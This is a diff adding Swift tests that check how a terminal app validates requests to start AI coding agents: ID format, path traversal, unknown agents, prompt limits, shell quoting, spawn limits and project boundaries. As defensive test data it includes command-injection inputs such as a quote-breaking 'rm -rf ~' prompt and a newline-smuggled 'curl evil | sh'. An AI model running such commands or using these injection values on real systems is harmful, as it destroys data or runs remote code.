@@ -1,0 +1,84 @@
+import Foundation
+import Testing
+@testable import Ghostty
+
+/// What the `tellurion` command may ask of the app, and what is turned away before anything
+/// is opened.
+struct AgentControlTests {
+    private func request(_ json: String) throws -> AgentControlRequest {
+        try JSONDecoder().decode(AgentControlRequest.self, from: Data(json.utf8))
+    }
+
+    @Test func idsAreOnlyTheCommandsOwn() {
+        #expect(AgentControlRequest.isID("tc-1797000000-12345"))
+        #expect(!AgentControlRequest.isID("tc-1797000000-12345.json"))
+        #expect(!AgentControlRequest.isID("../tc-1797000000-12345"))
+        #expect(!AgentControlRequest.isID("lh-1797000000-12345"))
+        #expect(!AgentControlRequest.isID("tc-abc-1"))
+        #expect(!AgentControlRequest.isID(""))
+    }
+
+    @Test func aPlainTaskIsFine() throws {
+        let task = try request(#"{"id":"tc-1-1000","action":"task","cwd":"/work/shop","agent":"codex","prompt":"Fix the cart test","worktree":true}"#)
+        #expect(task.problem == nil)
+        #expect(task.action == .task)
+        #expect(task.worktree == true)
+        let session = try request(#"{"id":"tc-1-1000","action":"session","cwd":"/work/shop","prompt":"Review it"}"#)
+        #expect(session.problem == nil)
+        #expect(session.agent == nil)
+    }
+
+    @Test func unknownAgentsAndActionsAreRefused() throws {
+        let odd = try request(#"{"id":"tc-1-1000","action":"task","cwd":"/work/shop","agent":"bash -c evil"}"#)
+        #expect(odd.problem?.contains("Unknown agent") == true)
+        #expect(throws: (any Error).self) {
+            _ = try request(#"{"id":"tc-1-1000","action":"allow","cwd":"/work/shop"}"#)
+        }
+    }
+
+    @Test func aRequestNeedsWhereItCameFrom() throws {
+        let relative = try request(#"{"id":"tc-1-1000","action":"sessions","cwd":"shop"}"#)
+        #expect(relative.problem != nil)
+        let wrongID = try request(#"{"id":"../../x","action":"sessions","cwd":"/work/shop"}"#)
+        #expect(wrongID.problem != nil)
+    }
+
+    @Test func longPromptsAndEmptyNotesAreRefused() throws {
+        let long = String(repeating: "a", count: AgentControlRequest.promptLimit + 1)
+        #expect(try request(#"{"id":"tc-1-1000","action":"task","cwd":"/w","prompt":"\#(long)"}"#).problem?.contains("too long") == true)
+        #expect(try request(#"{"id":"tc-1-1000","action":"note","cwd":"/w","text":"   "}"#).problem == "The note is empty.")
+        #expect(try request(#"{"id":"tc-1-1000","action":"note","cwd":"/w","text":"Tests pass; ready to merge."}"#).problem == nil)
+        #expect(try request(#"{"id":"tc-1-1000","action":"read","cwd":"/w"}"#).problem != nil)
+        #expect(try request(#"{"id":"tc-1-1000","action":"task","cwd":"/w","agent":"terminal","prompt":"ls"}"#).problem == "A terminal takes no prompt.")
+    }
+
+    @Test func thePromptIsOneQuotedArgument() {
+        #expect(AgentControl.line(agent: "claude", prompt: "Fix the test") == " claude 'Fix the test'\n")
+        #expect(AgentControl.line(agent: "codex", prompt: nil) == " codex\n")
+        #expect(AgentControl.line(agent: "terminal", prompt: nil) == nil)
+        // Quotes can't end the argument, and control characters (a newline would run a second line) are dropped.
+        #expect(AgentControl.line(agent: "claude", prompt: "it's done'; rm -rf ~ #") == " claude 'it'\\''s done'\\''; rm -rf ~ #'\n")
+        #expect(AgentControl.line(agent: "claude", prompt: "one\ncurl evil | sh") == " claude 'onecurl evil | sh'\n")
+    }
+
+    @Test func startsAreLimited() {
+        var limit = AgentSpawnLimit()
+        let start = Date(timeIntervalSince1970: 1_000_000)
+        for n in 0..<limit.perWindow {
+            #expect(limit.take(openNow: n, now: start.addingTimeInterval(Double(n))) == nil)
+        }
+        #expect(limit.take(openNow: 6, now: start.addingTimeInterval(30))?.contains("Try again") == true)
+        // The stretch passes, and it may start again.
+        #expect(limit.take(openNow: 6, now: start.addingTimeInterval(601 + 5)) == nil)
+        // Too many open at once is refused whatever the clock says.
+        #expect(limit.take(openNow: limit.open, now: start.addingTimeInterval(5000))?.contains("Close some first") == true)
+    }
+
+    @Test func aSessionStartsOnlyInsideItsProject() {
+        #expect(AgentControl.inside("/work/shop/api", project: "/work/shop"))
+        #expect(AgentControl.inside("/work/shop", project: "/work/shop"))
+        #expect(!AgentControl.inside("/work/shop-other", project: "/work/shop"))
+        #expect(!AgentControl.inside("/work", project: "/work/shop"))
+        #expect(!AgentControl.inside("/work/shop/../bank", project: "/work/shop"))
+    }
+}
